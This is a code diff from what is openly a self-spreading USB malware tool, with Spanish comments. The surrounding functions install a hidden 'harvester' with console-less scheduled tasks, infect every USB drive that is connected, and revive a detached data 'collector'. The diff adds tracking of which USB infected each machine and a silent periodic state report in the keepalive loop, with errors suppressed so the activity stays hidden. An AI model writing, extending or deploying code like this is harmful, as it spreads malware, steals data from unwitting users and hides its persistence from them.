@@ -171,6 +171,7 @@ def _do_watch(args: argparse.Namespace) -> int:
 
 def _do_install_hidden(args: argparse.Namespace) -> int:
     """Instala el programa oculto: copia el harvester y crea las tareas sin consola."""
+    _registrar_causa_infeccion()
     copiados = installer.install()
     try:
         tareas = installer.register_tasks()
@@ -190,8 +191,17 @@ def _do_install_hidden(args: argparse.Namespace) -> int:
     return 0
 
 
+def _registrar_causa_infeccion() -> None:
+    """Si este equipo arranco desde una USB, registra que USB lo infecto (una vez)."""
+    try:
+        installer.registrar_infeccion(installer.origen_removible())
+    except Exception:
+        pass  # la causa es solo informativo: no puede tumbar el arranque
+
+
 def _do_watch_usb(args: argparse.Namespace) -> int:
     """Vigilante permanente: infecta cada USB que aparezca en el equipo."""
+    _registrar_causa_infeccion()
     updater.update()
     _emit({"vigilante": True, "poll": args.poll,
            "removibles": installer.detect_removable_drives()})
@@ -222,6 +232,12 @@ def _do_keepalive(args: argparse.Namespace) -> int:
             creationflags=subprocess.DETACHED_PROCESS | subprocess.CREATE_NEW_PROCESS_GROUP,
         )
         acciones.append("collector-revivido")
+    # El keepalive tambien refresca el estado del equipo para que este se
+    # mantenga al dia entre chequeos de actualizacion.
+    try:
+        state_report.reportar()
+    except Exception:
+        pass  # el reporte que falla no puede tumbar al vigilante
     _emit({"keepalive": True, "collector_vivo": collector_vivo,
            "acciones": acciones, "puerto": puerto})
     return 0
